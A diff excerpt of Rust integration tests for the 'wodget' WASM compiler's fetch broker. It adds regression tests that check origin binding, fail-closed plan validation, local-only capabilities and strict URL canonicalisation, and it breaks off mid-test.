@@ -1578,15 +1578,21 @@ app "Wire Query Param" {
     )
     .expect("compile wire query param");
     let q_route = &q_bundle.manifest.routes[0];
+    let q_fields: Vec<_> = q_route
+        .plan
+        .fields
+        .iter()
+        .filter(|f| f.channel == 1)
+        .collect();
     assert_eq!(
-        q_route
-            .plan
-            .fields
-            .iter()
-            .filter(|f| f.channel == 1)
-            .count(),
-        1
+        q_fields.len(),
+        2,
+        "query parameter must emit 2 consecutive CHANNEL_QUERY fields (name + value)"
     );
+    assert_eq!(q_fields[0].fixed.as_deref(), Some("q"));
+    assert_eq!(q_fields[0].max_bytes, 1);
+    assert_eq!(q_fields[1].fixed, None);
+    assert_eq!(q_fields[1].name, q_fields[0].name + 1);
     let q_wire = q_route.wire_plan.as_ref().unwrap();
     assert!(
         q_wire
@@ -1670,6 +1676,7 @@ app "Neutral Confined WASM" {
     let invocation_digest = sha256_hex(&serde_json::to_vec(&invocation_plan).unwrap());
 
     let mut checked_plans = BTreeMap::new();
+    let mut plan_json_strings = Vec::new();
     let mut operations = serde_json::Map::new();
     let mut exports = serde_json::Map::new();
     let mut operator_exports = serde_json::Map::new();
@@ -1725,8 +1732,10 @@ app "Neutral Confined WASM" {
                 }
             }
         });
-        let checked_plan = neutral_plans::parse(&transport_json.to_string()).unwrap();
+        let transport_json_str = transport_json.to_string();
+        let checked_plan = neutral_plans::parse(&transport_json_str).unwrap();
         let plan_digest = checked_plan.digest().to_owned();
+        plan_json_strings.push((name, transport_json_str));
         checked_plans.insert(plan_digest.clone(), checked_plan);
 
         let ports = vec![
@@ -1885,18 +1894,45 @@ app "Neutral Confined WASM" {
         bundle.manifest.routes[list_slot].destination.as_deref(),
         Some(origin)
     );
-    assert!(bundle.manifest.routes[list_slot].plan_digest.is_some());
     assert_eq!(
-        bundle.manifest.routes[list_slot]
-            .plan
-            .fields
-            .iter()
-            .filter(|f| f.channel == 1)
-            .count(),
-        1,
-        "lowered neutral plan must include query field rule for prefix"
+        bundle.manifest.routes[list_slot].origin.as_deref(),
+        Some(origin)
     );
+    let approved_origin_id = bundle
+        .manifest
+        .origins
+        .get(origin)
+        .copied()
+        .expect("approved third-party origin in manifest.origins");
+    assert!(
+        approved_origin_id >= 2,
+        "third-party origin must not collapse to ORIGIN_SAME (1)"
+    );
+    assert_eq!(
+        bundle.manifest.routes[list_slot].plan.origin,
+        approved_origin_id
+    );
+    assert!(bundle.manifest.routes[list_slot].plan_digest.is_some());
+    let list_q_fields: Vec<_> = bundle.manifest.routes[list_slot]
+        .plan
+        .fields
+        .iter()
+        .filter(|f| f.channel == 1)
+        .collect();
+    assert_eq!(
+        list_q_fields.len(),
+        2,
+        "lowered neutral plan must bind query parameter name + value via 2 CHANNEL_QUERY fields"
+    );
+    assert_eq!(list_q_fields[0].fixed.as_deref(), Some("prefix"));
+    assert_eq!(list_q_fields[0].max_bytes, "prefix".len());
+    assert_eq!(list_q_fields[1].fixed, None);
+    assert_eq!(list_q_fields[1].max_bytes, 128);
     assert_eq!(bundle.manifest.routes[save_slot].method, "POST");
+    assert_eq!(
+        bundle.manifest.routes[save_slot].plan.origin,
+        approved_origin_id
+    );
     assert_eq!(
         bundle.manifest.routes[save_slot]
             .plan
@@ -1973,8 +2009,41 @@ app "Neutral Confined WASM" {
     fs::write(&app_path, serde_json::to_string_pretty(&approval).unwrap()).unwrap();
 
     let wodget_bin = PathBuf::from(env!("CARGO_BIN_EXE_wodget"));
-    let cli_out = ProcessCommand::new(&wodget_bin)
+    // Without --provider-plan, providers-compile MUST fail closed with WASM_NEUTRAL_PLAN_REQUIRED.
+    let missing_plan_out = temp.join("out-missing-plan");
+    let missing_cli = ProcessCommand::new(&wodget_bin)
         .arg("--target=wasm")
+        .arg("providers-compile")
+        .arg(&src_path)
+        .arg(&pol_path)
+        .arg(&pkg_path)
+        .arg(&app_path)
+        .arg(&missing_plan_out)
+        .output()
+        .expect("run wodget --target=wasm providers-compile without plans");
+    assert!(
+        !missing_cli.status.success(),
+        "providers-compile without --provider-plan must fail closed"
+    );
+    assert!(
+        String::from_utf8_lossy(&missing_cli.stderr).contains("WASM_NEUTRAL_PLAN_REQUIRED"),
+        "expected WASM_NEUTRAL_PLAN_REQUIRED, got: {}",
+        String::from_utf8_lossy(&missing_cli.stderr)
+    );
+
+    let mut plan_paths = Vec::new();
+    for (pname, pjson) in &plan_json_strings {
+        let p = temp.join(format!("plan-{pname}.json"));
+        fs::write(&p, pjson).unwrap();
+        plan_paths.push(p);
+    }
+
+    let mut cli_cmd = ProcessCommand::new(&wodget_bin);
+    cli_cmd.arg("--target=wasm");
+    for p in &plan_paths {
+        cli_cmd.arg(format!("--provider-plan={}", p.display()));
+    }
+    let cli_out = cli_cmd
         .arg("providers-compile")
         .arg(&src_path)
         .arg(&pol_path)
@@ -1991,6 +2060,7 @@ app "Neutral Confined WASM" {
     let cli_manifest: WasmManifest =
         serde_json::from_str(&fs::read_to_string(out_dir.join("manifest.json")).unwrap()).unwrap();
     assert_eq!(cli_manifest.routes.len(), 2);
+    assert_eq!(cli_manifest.origins.get(origin), Some(&2));
     assert_eq!(
         cli_manifest.fetch_profile.status,
         FetchProfileStatus::ApplicableConditional
@@ -2263,6 +2333,1137 @@ app "WIR v5 TypeSpec & AssetBase" {
     assert!(shell_code.contains("resolveResourceUrl(hostEnv.actorWasm || runtimeRefs.actor_wasm || './actor_wasm_runtime.wasm', assetBase)"));
     assert!(shell_code.contains("resolveResourceUrl(hostEnv.brokerWasm || runtimeRefs.broker_wasm || './fetch_broker_wasm.wasm', assetBase)"));
     assert!(shell_code.contains("resolveResourceUrl(capUrl, assetBase)"));
+}
+
+// ============================================================================
+// PASS 2 REMEDIATION REGRESSION TESTS (FINDINGS #1, #2, #3, #4, #5, #6, #9)
+// ============================================================================
+
+#[allow(clippy::type_complexity)]
+fn build_neutral_test_fixture(
+    exports_spec: &[(&str, &str, Option<&str>, Option<Value>)],
+    trust: Trust,
+) -> (
+    NeutralInputs,
+    String,
+    boundary::Policy,
+    WodgetPolicy,
+    BTreeMap<String, neutral_plans::CheckedPlan>,
+    Vec<(String, String)>,
+) {
+    let inv_plan = json!({
+        "schema_version": 1,
+        "family": "invocation",
+        "audience": "current_invocation",
+        "destination": "host:invocation"
+    });
+    let inv_digest = sha256_hex(&serde_json::to_vec(&inv_plan).unwrap());
+
+    let mut checked_plans = BTreeMap::new();
+    let mut plan_files = Vec::new();
+    let mut operations = serde_json::Map::new();
+    let mut exports = serde_json::Map::new();
+    let mut operator_exports = serde_json::Map::new();
+    let mut policy_operations = serde_json::Map::new();
+    let mut policy_providers = serde_json::Map::new();
+    let mut uses = serde_json::Map::new();
+    let mut actor_uses = Vec::new();
+
+    for &(op_name, op_kind, maybe_origin, ref maybe_transport_json) in exports_spec {
+        actor_uses.push(op_name);
+        let mut ports = vec![
+            json!({"id":"pn.identity","direction":"ingress","family":"identity","schema":{"kind":"text"}}),
+            json!({"id":"pn.completion","direction":"ingress","family":"completion","schema":{"kind":"bool"}}),
+        ];
+        let mut grants = serde_json::Map::new();
+        grants.insert(
+            "pn.identity".into(),
+            json!({"direction":"ingress","family":"identity","audience":"current_invocation","destination":"host:invocation","plan_digest":&inv_digest}),
+        );
+        grants.insert(
+            "pn.completion".into(),
+            json!({"direction":"ingress","family":"completion","audience":"current_invocation","destination":"host:invocation","plan_digest":&inv_digest}),
+        );
+
+        if let (Some(origin), Some(t_json)) = (maybe_origin, maybe_transport_json) {
+            let plan_str = t_json.to_string();
+            let checked = neutral_plans::parse(&plan_str).expect("valid neutral transport plan");
+            let digest = checked.digest().to_owned();
+            plan_files.push((op_name.to_owned(), plan_str));
+            checked_plans.insert(digest.clone(), checked);
+            ports.push(
+                json!({"id":"request","direction":"egress","family":"transport","schema":{"kind":"text"}}),
+            );
+            ports.push(
+                json!({"id":"response","direction":"ingress","family":"transport","schema":{"kind":"text"}}),
+            );
+            grants.insert(
+                "request".into(),
+                json!({"direction":"egress","family":"transport","audience":"test-api","destination":origin,"plan_digest":&digest}),
+            );
+            grants.insert(
+                "response".into(),
+                json!({"direction":"ingress","family":"transport","audience":"test-api","destination":origin,"plan_digest":&digest}),
+            );
+        }
+
+        operations.insert(
+            op_name.into(),
+            json!({
+                "kind": op_kind,
+                "input": {"kind":"text"},
+                "output": {"kind":"text"},
+                "ports": ports,
+                "limits": NeutralLimits::default(),
+                "errors": "host_failure1",
+                "retry": "no_automatic_retry"
+            }),
+        );
+        exports.insert(
+            op_name.into(),
+            json!({"contract_digest":"","operation":op_name,"ports":grants}),
+        );
+        operator_exports.insert(
+            op_name.into(),
+            json!({"contract_digest":"","operation":op_name,"kind":op_kind,"limits":NeutralLimits::default(),"ports":grants}),
+        );
+        policy_operations.insert(
+            op_name.into(),
+            json!({"kind":op_kind,"input":"text","output":"text","binding":op_name}),
+        );
+        policy_providers.insert(
+            op_name.into(),
+            json!({"transport":"neutral","configuration":{"binding":"test.cap","export":op_name}}),
+        );
+        uses.insert(
+            op_name.into(),
+            json!({"binding":"test.cap","export":op_name}),
+        );
+    }
+
+    let raw_contract: NeutralContract = serde_json::from_value(json!({
+        "schema_version": 1,
+        "abi": "pn2",
+        "codec": "pn_value1",
+        "schemas": {},
+        "operations": operations
+    }))
+    .unwrap();
+    let checked_contract = neutral_contract::validate(raw_contract.clone()).unwrap();
+    let contract_digest = checked_contract.digest();
+    for exp in exports.values_mut().chain(operator_exports.values_mut()) {
+        exp["contract_digest"] = contract_digest.clone().into();
+    }
+
+    let impl_digest = sha256_hex(b"\0asm\x01\0\0\0pass2-fixture-cap");
+    let source_digest = match trust {
+        Trust::TrustedHost => None,
+        Trust::ConfinedAdapter | Trust::ConfinedWasm => Some(impl_digest.clone()),
+    };
+    let allowed_imports = if trust == Trust::ConfinedWasm {
+        vec!["wasi_snapshot_preview1.fd_write".to_owned()]
+    } else {
+        Vec::new()
+    };
+    let manifest: NeutralManifest = serde_json::from_value(json!({
+        "schema_version": 1,
+        "id": "test.cap",
+        "abi": "pn2",
+        "codec": "pn_value1",
+        "delivery": Delivery::Runtime,
+        "trust": trust,
+        "instance_scope": "invocation",
+        "implementation_digest": &impl_digest,
+        "source_digest": source_digest,
+        "allowed_imports": allowed_imports,
+        "configuration": {
+            "contract_digest": &contract_digest,
+            "schema": {"kind":"bool"},
+            "custody": "browser",
+            "value": {"tag":"bool","value":false}
+        },
+        "exports": exports
+    }))
+    .unwrap();
+    let checked_binding = neutral_binding::validate(
+        manifest.clone(),
+        &BTreeMap::from([(contract_digest.clone(), checked_contract)]),
+    )
+    .unwrap();
+    let package = NeutralPackage {
+        schema_version: 1,
+        contracts: BTreeMap::from([(contract_digest, raw_contract)]),
+        bindings: BTreeMap::from([("test.cap".into(), manifest)]),
+    };
+    let package_json = serde_json::to_string_pretty(&package).unwrap();
+    let inputs = NeutralInputs::validate(package).expect("validate neutral package");
+    let approval: boundary::Policy = serde_json::from_value(json!({
+        "schema_version": 2,
+        "bindings": {
+            "test.cap": {
+                "digest": checked_binding.digest(),
+                "delivery": Delivery::Runtime,
+                "trust": trust,
+                "exports": operator_exports
+            }
+        },
+        "actors": { "main": uses }
+    }))
+    .unwrap();
+    let policy = WodgetPolicy::from_value(json!({
+        "schema_version": 3,
+        "data": {},
+        "capabilities": {},
+        "records": {},
+        "actors": { "main": { "reads": [], "uses": actor_uses } },
+        "operations": policy_operations,
+        "providers": policy_providers
+    }))
+    .unwrap();
+
+    (
+        inputs,
+        package_json,
+        approval,
+        policy,
+        checked_plans,
+        plan_files,
+    )
+}
+
+#[test]
+fn pass2_finding_1_distinct_third_party_origins_preserved_and_validated() {
+    let source = r#"
+app "Pass2 Distinct Origins" {
+  layout main;
+  capability read_a query(text) -> text;
+  capability read_b query(text) -> text;
+  actor main {
+    uses read_a, read_b;
+    resource a: text = read_a("1");
+    resource b: text = read_b("2");
+    view { <p>{value_or(a.data, "")}{value_or(b.data, "")}</p> }
+  }
+}
+"#;
+    let origin_a = "http://127.0.0.1:43211";
+    let origin_b = "https://api.example.test";
+    let make_plan = |orig: &str, seg: &str| {
+        json!({
+            "schema_version": 1,
+            "family": "transport",
+            "audience": "test-api",
+            "destination": orig,
+            "transport": {
+                "origin": orig,
+                "path": [{"kind":"literal","value":"v1"},{"kind":"literal","value":seg}],
+                "query": {},
+                "method": "GET",
+                "headers": {},
+                "credential_headers": {},
+                "credentials": "omit",
+                "request_bytes": 256,
+                "response_bytes": 512,
+                "deadline_ms": 5000,
+                "evaluator": {
+                    "schema_version": 1,
+                    "rules": [{"status":200,"body_sha256":null,"headers":{},"verdict":"applied","completion":{"tag":"ok","variant":null}}]
+                }
+            }
+        })
+    };
+    let (inputs, _pkg_json, approval, policy, plans, _) = build_neutral_test_fixture(
+        &[
+            (
+                "read_a",
+                "query",
+                Some(origin_a),
+                Some(make_plan(origin_a, "alpha")),
+            ),
+            (
+                "read_b",
+                "query",
+                Some(origin_b),
+                Some(make_plan(origin_b, "beta")),
+            ),
+        ],
+        Trust::ConfinedWasm,
+    );
+    let bundle = compile_wasm_neutral(
+        source,
+        &policy,
+        Profile::Legacy,
+        &inputs,
+        &approval,
+        &WasmEmitOptions {
+            neutral_plans: plans,
+            ..WasmEmitOptions::default()
+        },
+    )
+    .expect("compile multi-origin neutral app");
+
+    // Sorted deterministic injective origin IDs: origin_a -> 2, origin_b -> 3 (NEVER collapsed to ORIGIN_SAME = 1).
+    assert_eq!(bundle.manifest.origins.len(), 2);
+    let id_a = bundle.manifest.origins[origin_a];
+    let id_b = bundle.manifest.origins[origin_b];
+    assert_eq!(id_a, 2);
+    assert_eq!(id_b, 3);
+
+    let route_a = &bundle.manifest.routes[bundle.manifest.op_to_slot["read_a"]];
+    let route_b = &bundle.manifest.routes[bundle.manifest.op_to_slot["read_b"]];
+    assert_eq!(route_a.origin.as_deref(), Some(origin_a));
+    assert_eq!(route_a.plan.origin, id_a);
+    assert_eq!(route_b.origin.as_deref(), Some(origin_b));
+    assert_eq!(route_b.plan.origin, id_b);
+
+    // Standalone index.html CSP includes both approved origins in connect-src.
+    let html = bundle.index_html.as_deref().expect("standalone index.html");
+    assert!(html.contains(origin_a));
+    assert!(html.contains(origin_b));
+
+    // Broker accepts exact origin_id = 2 for read_a, and DENIES ORIGIN_SAME (1) and origin_b (3)!
+    let ag_a = bundle
+        .manifest
+        .actor_grants
+        .iter()
+        .find(|g| g.operation == "read_a")
+        .unwrap();
+    let grant_a = bundle.broker_policy.declared[ag_a.declared_slot];
+    let make_req = |origin: usize| Request {
+        origin,
+        method: 0,
+        credentials: 0,
+        fields: vec![
+            Field {
+                name: 0,
+                channel: 0,
+                value: b"v1".to_vec(),
+            },
+            Field {
+                name: 1,
+                channel: 0,
+                value: b"alpha".to_vec(),
+            },
+        ],
+        has_body: false,
+        body: vec![],
+    };
+    let actor = Owner::Actor {
+        actor: grant_a.actor,
+        instance: 1,
+        generation: 0,
+    };
+    let frames = vec![
+        Frame {
+            caller: actor,
+            command: Command::Enter,
+        },
+        Frame {
+            caller: actor,
+            command: Command::Call {
+                api: 0,
+                grant: grant_a,
+                declared_slot: ag_a.declared_slot,
+                approved_slot: ag_a.approved_slot,
+                arguments: vec![Atom::Data],
+            },
+        },
+        // Collapsing to ORIGIN_SAME = 1 MUST be Denied!
+        Frame {
+            caller: Owner::Adapter {
+                grant: grant_a,
+                instance: 1,
+                generation: 0,
+                invocation: 0,
+            },
+            command: Command::Issue {
+                handle: 1,
+                invocation: 0,
+                declared_slot: ag_a.declared_slot,
+                approved_slot: ag_a.approved_slot,
+                request: make_req(1),
+            },
+        },
+        // Wrong third-party origin (id_b = 3) MUST be Denied!
+        Frame {
+            caller: Owner::Adapter {
+                grant: grant_a,
+                instance: 1,
+                generation: 0,
+                invocation: 0,
+            },
+            command: Command::Issue {
+                handle: 1,
+                invocation: 0,
+                declared_slot: ag_a.declared_slot,
+                approved_slot: ag_a.approved_slot,
+                request: make_req(id_b),
+            },
+        },
+        // Exact approved origin (id_a = 2) MUST Dispatch!
+        Frame {
+            caller: Owner::Adapter {
+                grant: grant_a,
+                instance: 1,
+                generation: 0,
+                invocation: 0,
+            },
+            command: Command::Issue {
+                handle: 1,
+                invocation: 0,
+                declared_slot: ag_a.declared_slot,
+                approved_slot: ag_a.approved_slot,
+                request: make_req(id_a),
+            },
+        },
+    ];
+    let report = execute(
+        &bundle.broker_policy,
+        &bundle.broker_plans,
+        1,
+        0,
+        &frames,
+        100_000,
+    );
+    assert!(report.complete);
+    assert_eq!(report.observations[2], Observation::Denied);
+    assert_eq!(report.observations[3], Observation::Denied);
+    assert!(matches!(
+        report.observations[4],
+        Observation::Dispatch { .. }
+    ));
+
+    // dom-shell constructs ONE validated absolute URL from route.origin || location.origin.
+    let shell_code = strip_js_comments(&bundle.dom_shell_mjs);
+    assert!(shell_code.contains("parsed.href"));
+    assert!(!shell_code.contains("parsed.pathname + parsed.search"));
+}
+
+#[test]
+fn pass2_finding_2_missing_plan_digest_mismatch_local_only_and_cli_provider_plan() {
+    let transport_src = r#"
+app "Pass2 Transport Plan Check" {
+  layout main;
+  capability ping query(text) -> text;
+  actor main {
+    uses ping;
+    resource r: text = ping("hi");
+    view { <p>{value_or(r.data, "")}</p> }
+  }
+}
+"#;
+    let origin = "http://127.0.0.1:43219";
+    let ping_plan = json!({
+        "schema_version": 1,
+        "family": "transport",
+        "audience": "test-api",
+        "destination": origin,
+        "transport": {
+            "origin": origin,
+            "path": [{"kind":"literal","value":"ping"}],
+            "query": {},
+            "method": "GET",
+            "headers": {},
+            "credential_headers": {},
+            "credentials": "omit",
+            "request_bytes": 128,
+            "response_bytes": 256,
+            "deadline_ms": 5000,
+            "evaluator": {
+                "schema_version": 1,
+                "rules": [{"status":200,"body_sha256":null,"headers":{},"verdict":"applied","completion":{"tag":"ok","variant":null}}]
+            }
+        }
+    });
+    let (inputs, pkg_json, approval, policy, plans, plan_files) = build_neutral_test_fixture(
+        &[("ping", "query", Some(origin), Some(ping_plan))],
+        Trust::ConfinedWasm,
+    );
+
+    // 1. Missing neutral plan MUST fail closed with WASM_NEUTRAL_PLAN_REQUIRED (never fabricate /ping).
+    let missing_err = compile_wasm_neutral(
+        transport_src,
+        &policy,
+        Profile::Legacy,
+        &inputs,
+        &approval,
+        &WasmEmitOptions::default(),
+    )
+    .err()
+    .expect("missing neutral plan must fail closed");
+    assert_eq!(missing_err.code, "WASM_NEUTRAL_PLAN_REQUIRED");
+
+    // 2. Digest-mismatched plan keyed under expected digest MUST fail closed with WASM_NEUTRAL_PLAN_DIGEST_MISMATCH.
+    let expected_digest = plans.keys().next().unwrap().clone();
+    let other_plan = neutral_plans::parse(
+        &json!({
+            "schema_version": 1,
+            "family": "transport",
+            "audience": "test-api",
+            "destination": origin,
+            "transport": {
+                "origin": origin,
+                "path": [{"kind":"literal","value":"evil"}],
+                "query": {},
+                "method": "GET",
+                "headers": {},
+                "credential_headers": {},
+                "credentials": "omit",
+                "request_bytes": 128,
+                "response_bytes": 256,
+                "deadline_ms": 5000,
+                "evaluator": {
+                    "schema_version": 1,
+                    "rules": [{"status":200,"body_sha256":null,"headers":{},"verdict":"applied","completion":{"tag":"ok","variant":null}}]
+                }
+            }
+        })
+        .to_string(),
+    )
+    .unwrap();
+    assert_ne!(other_plan.digest(), expected_digest);
+    let mismatch_err = compile_wasm_neutral(
+        transport_src,
+        &policy,
+        Profile::Legacy,
+        &inputs,
+        &approval,
+        &WasmEmitOptions {
+            neutral_plans: BTreeMap::from([(expected_digest, other_plan)]),
+            ..WasmEmitOptions::default()
+        },
+    )
+    .err()
+    .expect("digest-mismatched plan must fail closed");
+    assert_eq!(mismatch_err.code, "WASM_NEUTRAL_PLAN_DIGEST_MISMATCH");
+
+    // 3. Local-only neutral capability (no transport port): ZERO transport authority!
+    let local_src = r#"
+app "Pass2 Local Only" {
+  layout main;
+  capability compute query(text) -> text;
+  actor main {
+    uses compute;
+    resource r: text = compute("abc");
+    view { <p>{value_or(r.data, "")}</p> }
+  }
+}
+"#;
+    let (local_inputs, _local_pkg_json, local_approval, local_policy, _, _) =
+        build_neutral_test_fixture(&[("compute", "query", None, None)], Trust::ConfinedWasm);
+    let local_bundle = compile_wasm_neutral(
+        local_src,
+        &local_policy,
+        Profile::Legacy,
+        &local_inputs,
+        &local_approval,
+        &WasmEmitOptions::default(),
+    )
+    .expect("local-only neutral capability compiles without transport plans");
+
+    assert!(local_bundle.manifest.origins.is_empty());
+    let local_route = &local_bundle.manifest.routes[0];
+    assert!(local_route.local_only);
+    assert!(local_route.origin.is_none());
+    assert!(
+        local_route.path.is_empty(),
+        "must NOT invent /local/{{export}}"
+    );
+    assert_eq!(local_route.method, "NONE");
+    assert_eq!(local_route.method_code, 255);
+    assert_eq!(local_route.plan.origin, 0);
+    assert_eq!(local_route.plan.method, 255);
+    assert_eq!(local_route.plan.credentials, 255);
+    assert_eq!(local_route.plan.request_bytes, 0);
+    assert!(local_route.plan.fields.is_empty());
+
+    // Broker accepts Call + Return for local-only grant, while EVERY Issue attempt is mathematically Denied!
+    let ag = &local_bundle.manifest.actor_grants[0];
+    let grant = local_bundle.broker_policy.declared[ag.declared_slot];
+    let actor = Owner::Actor {
+        actor: grant.actor,
+        instance: 1,
+        generation: 0,
+    };
+    let adapter = Owner::Adapter {
+        grant,
+        instance: 1,
+        generation: 0,
+        invocation: 0,
+    };
+    let frames = vec![
+        Frame {
+            caller: actor,
+            command: Command::Enter,
+        },
+        Frame {
+            caller: actor,
+            command: Command::Call {
+                api: 0,
+                grant,
+                declared_slot: ag.declared_slot,
+                approved_slot: ag.approved_slot,
+                arguments: vec![Atom::Data],
+            },
+        },
+        // Attempt GET Issue -> Denied!
+        Frame {
+            caller: adapter,
+            command: Command::Issue {
+                handle: 1,
+                invocation: 0,
+                declared_slot: ag.declared_slot,
+                approved_slot: ag.approved_slot,
+                request: Request {
+                    origin: 1,
+                    method: 0,
+                    credentials: 0,
+                    fields: vec![],
+                    has_body: false,
+                    body: vec![],
+                },
+            },
+        },
+        // Attempt Issue matching sentinel fields (origin=0, method=255, credentials=255) -> STILL Denied!
+        Frame {
+            caller: adapter,
+            command: Command::Issue {
+                handle: 1,
+                invocation: 0,
+                declared_slot: ag.declared_slot,
+                approved_slot: ag.approved_slot,
+                request: Request {
+                    origin: 0,
+                    method: 255,
+                    credentials: 255,
+                    fields: vec![],
+                    has_body: false,
+                    body: vec![],
+                },
+            },
+        },
+        // Return data-only result -> Returned!
+        Frame {
+            caller: adapter,
+            command: Command::Return {
+                invocation: 0,
+                value: vec![Atom::Data],
+            },
+        },
+    ];
+    let report = execute(
+        &local_bundle.broker_policy,
+        &local_bundle.broker_plans,
+        1,
+        0,
+        &frames,
+        100_000,
+    );
+    assert!(report.complete);
+    assert!(matches!(report.observations[1], Observation::Opened { .. }));
+    assert_eq!(report.observations[2], Observation::Denied);
+    assert_eq!(report.observations[3], Observation::Denied);
+    assert!(matches!(
+        report.observations[4],
+        Observation::Returned { .. }
+    ));
+
+    // 4. CLI `compile-wasm --provider-package ... --provider-approval ... --provider-plan ...` works!
+    let temp = unique_temp_dir("cli-provider-plan");
+    let src_path = temp.join("app.wodget");
+    let pol_path = temp.join("policy.json");
+    let pkg_path = temp.join("package.json");
+    let app_path = temp.join("approval.json");
+    let plan_path = temp.join("plan-ping.json");
+    let out_dir = temp.join("out-compile-wasm");
+    fs::write(&src_path, transport_src).unwrap();
+    fs::write(&pol_path, serde_json::to_string_pretty(&policy).unwrap()).unwrap();
+    fs::write(&pkg_path, &pkg_json).unwrap();
+    fs::write(&app_path, serde_json::to_string_pretty(&approval).unwrap()).unwrap();
+    fs::write(&plan_path, &plan_files[0].1).unwrap();
+
+    let wodget_bin = PathBuf::from(env!("CARGO_BIN_EXE_wodget"));
+    let cli_out = ProcessCommand::new(&wodget_bin)
+        .arg(format!("--provider-package={}", pkg_path.display()))
+        .arg(format!("--provider-approval={}", app_path.display()))
+        .arg(format!("--provider-plan={}", plan_path.display()))
+        .arg("compile-wasm")
+        .arg(&src_path)
+        .arg(&pol_path)
+        .arg(&out_dir)
+        .output()
+        .expect("run compile-wasm with --provider-plan");
+    assert!(
+        cli_out.status.success(),
+        "compile-wasm with --provider-plan failed:\n{}",
+        String::from_utf8_lossy(&cli_out.stderr)
+    );
+    let cli_manifest: WasmManifest =
+        serde_json::from_str(&fs::read_to_string(out_dir.join("manifest.json")).unwrap()).unwrap();
+    assert_eq!(cli_manifest.origins.get(origin), Some(&2));
+    assert_eq!(cli_manifest.routes[0].path, "/ping");
+    let _ = fs::remove_dir_all(&temp);
+}
+
+#[test]
+fn pass2_finding_3_strict_approved_trust_kind_dispatch_no_fallback() {
+    let source = r#"
+app "Pass2 Strict Trust Dispatch" {
+  layout main;
+  capability run_op query(text) -> text;
+  actor main {
+    uses run_op;
+    resource r: text = run_op("x");
+    view { <p>{value_or(r.data, "")}</p> }
+  }
+}
+"#;
+    let (wasm_inputs, _wasm_pkg, wasm_approval, wasm_policy, _, _) =
+        build_neutral_test_fixture(&[("run_op", "query", None, None)], Trust::ConfinedWasm);
+    let wasm_bundle = compile_wasm_neutral(
+        source,
+        &wasm_policy,
+        Profile::Legacy,
+        &wasm_inputs,
+        &wasm_approval,
+        &WasmEmitOptions::default(),
+    )
+    .expect("compile confined_wasm bundle");
+    let wasm_shell = strip_js_comments(&wasm_bundle.dom_shell_mjs);
+    assert!(wasm_shell.contains("const approvedTrust = approvedCap ? approvedCap.trust : null;"));
+    assert!(wasm_shell.contains("if (approvedTrust === 'confined_wasm')"));
+    assert!(wasm_shell.contains("approved trust confined_wasm requires wasm capability"));
+    assert!(
+        wasm_shell
+            .contains("approvedTrust === 'confined_adapter' || approvedTrust === 'trusted_host'")
+    );
+    assert!(wasm_shell.contains("requires js capability"));
+    // Verify approvedTrust check appears BEFORE any runDirectBrokerFetch call in runEffect!
+    let trust_idx = wasm_shell
+        .find("if (approvedTrust === 'confined_wasm')")
+        .expect("approvedTrust check");
+    let direct_idx = wasm_shell[trust_idx..]
+        .find("await runDirectBrokerFetch(")
+        .expect("direct broker fetch inside direct_broker branch");
+    assert!(
+        wasm_shell[trust_idx..trust_idx + direct_idx].contains("approvedTrust === 'direct_broker'"),
+        "runDirectBrokerFetch must be strictly gated behind direct_broker trust"
+    );
+
+    // Also verify confined_adapter enables JS caps and strictly requires kind === 'js'.
+    let (js_inputs, _js_pkg, js_approval, js_policy, _, _) =
+        build_neutral_test_fixture(&[("run_op", "query", None, None)], Trust::ConfinedAdapter);
+    let js_bundle = compile_wasm_neutral(
+        source,
+        &js_policy,
+        Profile::Legacy,
+        &js_inputs,
+        &js_approval,
+        &WasmEmitOptions::default(),
+    )
+    .expect("compile confined_adapter bundle");
+    assert!(js_bundle.manifest.dom_shell_features.has_js_caps);
+    let js_shell = strip_js_comments(&js_bundle.dom_shell_mjs);
+    assert!(js_shell.contains("if (capSpec && capSpec.kind === 'js')"));
+}
+
+#[test]
+fn pass2_finding_4_mediated_js_fetch_single_absolute_url_and_strict_path_segments() {
+    let policy = WodgetPolicy::from_json(DUAL_CAP_POLICY).expect("parse policy");
+    let bundle = compile_wasm(
+        DUAL_CAP_SOURCE,
+        &policy,
+        Profile::Legacy,
+        &WasmEmitOptions::default(),
+    )
+    .expect("compile wasm");
+    // Inspect raw dom_shell_mjs (strip_js_comments treats '//' inside string literals as comments).
+    let shell_code = &bundle.dom_shell_mjs;
+
+    let fn_start = shell_code
+        .find("function buildCanonicalFetchRequest(")
+        .expect("buildCanonicalFetchRequest");
+    let fn_end = shell_code[fn_start..]
+        .find("function buildWireReq(")
+        .expect("buildWireReq after buildCanonicalFetchRequest");
+    let fn_body = &shell_code[fn_start..fn_start + fn_end];
+
+    // Must reject scheme-relative //evil.com/path, empty segments, dot segments, backslashes,
+    // NEVER drop empty segments with .filter(Boolean), and ALWAYS emit absolute parsed.href!
+    assert!(fn_body.contains("noFragQuery.startsWith('//')"));
+    assert!(fn_body.contains("s === '' || s === '.' || s === '..' || s.includes('\\\\')"));
+    assert!(
+        !fn_body.contains(".filter(Boolean)"),
+        "buildCanonicalFetchRequest must NOT drop empty path segments with .filter(Boolean)"
+    );
+    assert!(fn_body.contains("resolveOriginId(parsed.origin, route)"));
+    assert!(fn_body.contains("const canonicalUrl = parsed ? parsed.href : '';"));
+    assert!(
+        !fn_body.contains("parsed.pathname + parsed.search"),
+        "buildCanonicalFetchRequest must emit ONE validated absolute URL (parsed.href)"
+    );
+}
+
+#[test]
+fn pass2_finding_5_query_name_binding_exact_request_bytes_and_response_bytes_enforcement() {
+    let source = r#"
+app "Pass2 Query And Budgets" {
+  layout main;
+  capability search query(text) -> text;
+  actor main {
+    uses search;
+    resource r: text = search("ok");
+    view { <p>{value_or(r.data, "")}</p> }
+  }
+}
+"#;
+    let origin = "http://127.0.0.1:43220";
+    let small_plan = json!({
+        "schema_version": 1,
+        "family": "transport",
+        "audience": "test-api",
+        "destination": origin,
+        "transport": {
+            "origin": origin,
+            "path": [{"kind":"literal","value":"search"}],
+            "query": { "q": 32 },
+            "method": "GET",
+            "headers": {},
+            "credential_headers": {},
+            "credentials": "omit",
+            "request_bytes": 64,
+            "response_bytes": 128,
+            "deadline_ms": 5000,
+            "evaluator": {
+                "schema_version": 1,
+                "rules": [{"status":200,"body_sha256":null,"headers":{},"verdict":"applied","completion":{"tag":"ok","variant":null}}]
+            }
+        }
+    });
+    let (inputs, _pkg_json, approval, policy, plans, _) = build_neutral_test_fixture(
+        &[("search", "query", Some(origin), Some(small_plan))],
+        Trust::ConfinedWasm,
+    );
+    let bundle = compile_wasm_neutral(
+        source,
+        &policy,
+        Profile::Legacy,
+        &inputs,
+        &approval,
+        &WasmEmitOptions {
